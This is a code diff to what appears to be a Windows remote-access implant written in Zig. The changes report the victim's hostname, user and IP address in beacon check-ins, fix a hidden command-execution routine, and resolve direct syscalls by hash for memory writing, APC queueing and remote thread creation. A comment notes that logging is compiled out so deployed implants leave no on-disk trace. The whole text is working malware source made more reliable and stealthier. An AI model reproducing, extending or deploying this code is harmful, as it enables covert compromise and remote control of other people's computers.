@@ -207,7 +207,46 @@ fn veh(pointers: *api.EXCEPTION_POINTERS) callconv(.winapi) i32 {
     return EXCEPTION_CONTINUE_SEARCH;
 }
 
+/// Allocates `n` bytes from `arena` with 8-byte alignment so the result is safe
+/// to @alignCast to Win32 structs containing pointers (IP_ADAPTER_INFO,
+/// ENUM_SERVICE_STATUS_PROCESSA, QUERY_SERVICE_CONFIGA, TOKEN_USER, ...).
+/// A plain arena.alloc(u8, n) is only 1-aligned, making @alignCast on it UB.
+fn allocAligned8(arena: std.mem.Allocator, n: usize) ?[]u8 {
+    if (n == 0) return &[_]u8{};
+    const words = (n + @sizeOf(u64) - 1) / @sizeOf(u64);
+    const buf = arena.alloc(u64, words) catch return null;
+    return @as([*]u8, @ptrCast(buf.ptr))[0..n];
+}
+
 // --- Gather real system info for checkin ---
+
+/// Returns the first non-zero IPv4 address from the local adapter list,
+/// falling back to "127.0.0.1" if resolution fails. The buffer is allocated
+/// with 8-byte alignment (via a u64 slice) so the IP_ADAPTER_INFO pointer cast
+/// is alignment-safe.
+fn getPrimaryIpAddress(arena: std.mem.Allocator) []const u8 {
+    var size: u32 = 0;
+    _ = GetAdaptersInfo(null, &size);
+    if (size == 0) return "127.0.0.1";
+
+    const words = arena.alloc(u64, (size + @sizeOf(u64) - 1) / @sizeOf(u64)) catch return "127.0.0.1";
+    // words.ptr is 8-aligned ([*]u64), so this cast to *IP_ADAPTER_INFO is alignment-safe.
+    const adapter_info: *api.IP_ADAPTER_INFO = @ptrCast(words.ptr);
+    if (GetAdaptersInfo(adapter_info, &size) != 0) return "127.0.0.1";
+
+    var current: ?*api.IP_ADAPTER_INFO = adapter_info;
+    while (current) |adapter| {
+        const ip_field = &adapter.IpAddressList.IpAddress.String;
+        const ip_len = std.mem.indexOf(u8, ip_field, "\x00") orelse ip_field.len;
+        const ip_str = ip_field[0..ip_len];
+        if (ip_str.len > 0 and !std.mem.eql(u8, ip_str, "0.0.0.0")) {
+            return arena.dupe(u8, ip_str) catch "127.0.0.1";
+        }
+        current = adapter.Next;
+    }
+    return "127.0.0.1";
+}
+
 fn buildCheckinPayload(arena: std.mem.Allocator) []u8 {
     var hostname_w: [256]u16 = undefined;
     var hostname_len: u32 = hostname_w.len;
@@ -232,15 +271,21 @@ fn buildCheckinPayload(arena: std.mem.Allocator) []u8 {
     const arch: []const u8 = if (@sizeOf(usize) == 8) "x64" else "x86";
     const sleep = current_sleep;
     const jitter = current_jitter;
-    
+    const ip_address = getPrimaryIpAddress(arena);
+
     return std.fmt.allocPrint(arena,
-        "{{\"agent_id\":\"{s}\",\"hostname\":\"{s}\",\"username\":\"{s}\",\"ip_address\":\"127.0.0.1\",\"pid\":{d},\"arch\":\"{s}\",\"sleep\":{d},\"jitter\":{d}}}",
-        .{ agent_id, hostname, username, pid, arch, sleep, jitter },
+        "{{\"agent_id\":\"{s}\",\"hostname\":\"{s}\",\"username\":\"{s}\",\"ip_address\":\"{s}\",\"pid\":{d},\"arch\":\"{s}\",\"sleep\":{d},\"jitter\":{d}}}",
+        .{ agent_id, hostname, username, ip_address, pid, arch, sleep, jitter },
     ) catch "";
 }
 
 // --- Trace logging with Timestamp and ID ---
 fn logToFile(arena: std.mem.Allocator, message: []const u8) void {
+    // OPSEC: flow logging to %TEMP%\lockjaw_agent.log is compiled in only when
+    // built with -Ddebug_logs=true (default off) so release implants leave no
+    // on-disk trace of beacon/task activity.
+    if (!build_options.debug_logs) return;
+
     var temp_path: [api.MAX_PATH]u8 = [_]u8{0} ** api.MAX_PATH;
     const path_len = GetTempPathA(api.MAX_PATH, &temp_path);
     if (path_len == 0) return;
@@ -293,7 +338,10 @@ fn runShell(arena: std.mem.Allocator, args: []const u8) []const u8 {
     var pipe_write: ?*anyopaque = null;
     if (CreatePipe(&pipe_read, &pipe_write, @ptrCast(&sa), 0) == 0) return "CreatePipe failed";
     defer _ = CloseHandle(pipe_read);
-    defer _ = CloseHandle(pipe_write);
+    // NOTE: pipe_write is intentionally NOT defer-closed. It must be closed
+    // explicitly (in every path below) before the read loop so that ReadFile
+    // observes EOF when the child exits; a defer here would double-close after
+    // the explicit close and corrupt the handle table.
 
     var si = std.mem.zeroes(api.STARTUPINFOW);
     si.cb = @sizeOf(api.STARTUPINFOW);
@@ -302,7 +350,13 @@ fn runShell(arena: std.mem.Allocator, args: []const u8) []const u8 {
     si.hStdError = pipe_write;
 
     var pi = std.mem.zeroes(api.PROCESS_INFORMATION);
-    if (CreateProcessW(null, @ptrCast(&cmd_w), null, null, 1, CREATE_NO_WINDOW, null, null, &si, &pi) == 0) return "CreateProcessW failed";
+    if (CreateProcessW(null, @ptrCast(&cmd_w), null, null, 1, CREATE_NO_WINDOW, null, null, &si, &pi) == 0) {
+        _ = CloseHandle(pipe_write);
+        return "CreateProcessW failed";
+    }
+    defer _ = CloseHandle(pi.hProcess);
+    defer _ = CloseHandle(pi.hThread);
+    // Close our copy of the write end so ReadFile sees EOF when the child exits.
     _ = CloseHandle(pipe_write);
 
     var out_buf: std.ArrayListUnmanaged(u8) = .empty;
@@ -502,7 +556,7 @@ fn dispatchTask(task: Task, arena: std.mem.Allocator) void {
                     var len: u32 = 0;
                     _ = GetTokenInformation(hToken.?, .TokenUser, null, 0, &len);
                     if (len > 0) {
-                        const token_user_buf = arena.alloc(u8, len) catch break;
+                        const token_user_buf = allocAligned8(arena, len) orelse break;
                         if (GetTokenInformation(hToken.?, .TokenUser, token_user_buf.ptr, len, &len) != 0) {
                             const tu = @as(*api.TOKEN_USER, @ptrCast(@alignCast(token_user_buf.ptr)));
                             var name_buf: [256]u8 = undefined;
@@ -601,7 +655,7 @@ fn dispatchTask(task: Task, arena: std.mem.Allocator) void {
             return;
         }
 
-        const buf = arena.alloc(u8, size) catch return;
+        const buf = allocAligned8(arena, size) orelse return;
         const adapter_info: *api.IP_ADAPTER_INFO = @ptrCast(@alignCast(buf.ptr));
 
         if (GetAdaptersInfo(adapter_info, &size) == 0) {
@@ -790,7 +844,7 @@ fn dispatchTask(task: Task, arena: std.mem.Allocator) void {
             return;
         }
 
-        const buffer = arena.alloc(u8, bytes_needed) catch {
+        const buffer = allocAligned8(arena, bytes_needed) orelse {
             sendResult(task.id, "OOM", arena);
             return;
         };
@@ -855,7 +909,7 @@ fn dispatchTask(task: Task, arena: std.mem.Allocator) void {
             return;
         }
 
-        const buffer = arena.alloc(u8, bytes_needed) catch return;
+        const buffer = allocAligned8(arena, bytes_needed) orelse return;
         const config = @as(*api.QUERY_SERVICE_CONFIGA, @ptrCast(@alignCast(buffer.ptr)));
 
         if (QueryServiceConfigA(hService, config, bytes_needed, &bytes_needed) != 0) {
@@ -919,6 +973,17 @@ fn sendResult(task_id: []const u8, output: []const u8, arena: std.mem.Allocator)
     logToFile(arena, "Flow: Send sequence finished.");
 }
 
+/// Resolves an ntdll syscall number by function-name hash. On failure the miss
+/// is logged (when built with -Ddebug_logs) and 0 is returned; syscalls.doSyscall
+/// treats 0 as an error instead of executing syscall 0, which would crash the
+/// process.
+fn resolveSsn(sa: std.mem.Allocator, ntdll_base: *anyopaque, comptime name: []const u8) u32 {
+    return syscalls.getSsn(ntdll_base, comptime crypto.djb2(name)) catch blk: {
+        logToFile(sa, std.fmt.allocPrint(sa, "WARN: failed to resolve SSN for {s}", .{name}) catch "WARN: SSN resolve failed");
+        break :blk 0;
+    };
+}
+
 pub fn main() !void {
     var gpa = std.heap.GeneralPurposeAllocator(.{}){};
     const allocator = gpa.allocator();
@@ -979,24 +1044,27 @@ pub fn main() !void {
     NtContinue           = @as(NtContinueFn, @ptrCast(api.getProcAddressByHash(ntdll_base, comptime crypto.djb2("NtContinue")) orelse return));
     RtlExitUserThread    = @as(api.RtlExitUserThreadFn, @ptrCast(api.getProcAddressByHash(ntdll_base, comptime crypto.djb2("RtlExitUserThread")) orelse return));
 
-    nt_protect_ssn = syscalls.getSsn(ntdll_base, comptime crypto.djb2("NtProtectVirtualMemory")) catch 0;
-    nt_allocate_ssn = syscalls.getSsn(ntdll_base, comptime crypto.djb2("NtAllocateVirtualMemory")) catch 0;
-    nt_write_ssn = syscalls.getSsn(ntdll_base, comptime crypto.djb2("NtWriteVirtualMemory")) catch 0;
-    nt_create_user_process_ssn = syscalls.getSsn(ntdll_base, comptime crypto.djb2("NtCreateUserProcess")) catch 0;
-    nt_queue_apc_ssn = syscalls.getSsn(ntdll_base, comptime crypto.djb2("NtQueueApcThread")) catch 0;
-    nt_resume_thread_ssn = syscalls.getSsn(ntdll_base, comptime crypto.djb2("NtResumeThread")) catch 0;
-    nt_create_section_ssn = syscalls.getSsn(ntdll_base, comptime crypto.djb2("NtCreateSection")) catch 0;
-    nt_map_view_of_section_ssn = syscalls.getSsn(ntdll_base, comptime crypto.djb2("NtMapViewOfSection")) catch 0;
-    nt_duplicate_object_ssn = syscalls.getSsn(ntdll_base, comptime crypto.djb2("NtDuplicateObject")) catch 0;
-    nt_create_thread_ex_ssn = syscalls.getSsn(ntdll_base, comptime crypto.djb2("NtCreateThreadEx")) catch 0;
-    nt_query_system_information_ssn = syscalls.getSsn(ntdll_base, comptime crypto.djb2("NtQuerySystemInformation")) catch 0;
-    nt_query_object_ssn = syscalls.getSsn(ntdll_base, comptime crypto.djb2("NtQueryObject")) catch 0;
-    nt_query_information_worker_factory_ssn = syscalls.getSsn(ntdll_base, comptime crypto.djb2("NtQueryInformationWorkerFactory")) catch 0;
-    nt_set_information_worker_factory_ssn = syscalls.getSsn(ntdll_base, comptime crypto.djb2("NtSetInformationWorkerFactory")) catch 0;
-    nt_query_information_process_ssn = syscalls.getSsn(ntdll_base, comptime crypto.djb2("NtQueryInformationProcess")) catch 0;
-    nt_read_virtual_memory_ssn = syscalls.getSsn(ntdll_base, comptime crypto.djb2("NtReadVirtualMemory")) catch 0;
+    nt_protect_ssn = resolveSsn(sa, ntdll_base, "NtProtectVirtualMemory");
+    nt_allocate_ssn = resolveSsn(sa, ntdll_base, "NtAllocateVirtualMemory");
+    nt_write_ssn = resolveSsn(sa, ntdll_base, "NtWriteVirtualMemory");
+    nt_create_user_process_ssn = resolveSsn(sa, ntdll_base, "NtCreateUserProcess");
+    nt_queue_apc_ssn = resolveSsn(sa, ntdll_base, "NtQueueApcThread");
+    nt_resume_thread_ssn = resolveSsn(sa, ntdll_base, "NtResumeThread");
+    nt_create_section_ssn = resolveSsn(sa, ntdll_base, "NtCreateSection");
+    nt_map_view_of_section_ssn = resolveSsn(sa, ntdll_base, "NtMapViewOfSection");
+    nt_duplicate_object_ssn = resolveSsn(sa, ntdll_base, "NtDuplicateObject");
+    nt_create_thread_ex_ssn = resolveSsn(sa, ntdll_base, "NtCreateThreadEx");
+    nt_query_system_information_ssn = resolveSsn(sa, ntdll_base, "NtQuerySystemInformation");
+    nt_query_object_ssn = resolveSsn(sa, ntdll_base, "NtQueryObject");
+    nt_query_information_worker_factory_ssn = resolveSsn(sa, ntdll_base, "NtQueryInformationWorkerFactory");
+    nt_set_information_worker_factory_ssn = resolveSsn(sa, ntdll_base, "NtSetInformationWorkerFactory");
+    nt_query_information_process_ssn = resolveSsn(sa, ntdll_base, "NtQueryInformationProcess");
+    nt_read_virtual_memory_ssn = resolveSsn(sa, ntdll_base, "NtReadVirtualMemory");
 
-    syscalls.syscall_gadget = syscalls.findSyscallGadget(ntdll_base) catch 0;
+    syscalls.syscall_gadget = syscalls.findSyscallGadget(ntdll_base) catch blk: {
+        logToFile(sa, "WARN: failed to locate syscall;ret gadget in ntdll");
+        break :blk 0;
+    };
 
     const advapi32_base = LoadLibraryA("advapi32.dll") orelse return;
     GetUserNameW = @as(GetUserNameWFn, @ptrCast(api.getProcAddressByHash(advapi32_base, comptime crypto.djb2("GetUserNameW")) orelse return));
